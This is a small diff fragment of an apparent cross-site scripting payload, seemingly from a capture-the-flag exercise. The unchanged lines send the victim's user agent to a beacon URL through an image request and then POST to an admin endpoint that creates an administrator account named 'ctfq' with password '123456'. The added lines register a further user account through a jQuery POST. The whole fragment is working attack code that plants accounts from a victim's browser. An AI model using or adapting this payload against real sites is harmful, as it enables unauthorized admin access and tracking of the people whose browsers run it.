@@ -5,6 +5,11 @@
           '&u=' + encodeURIComponent(navigator.userAgent) +
           '&t=' + Date.now();
   new Image().src = beacon + q;
+  $.post('/Home/Index/register', {
+    name: 'ctfxss1205',
+    pwd: '123456',
+    other: 'xss-marker'
+  });
   $.post('/Admin/Admin/add', {
     username: 'ctfq',
     password: '123456',
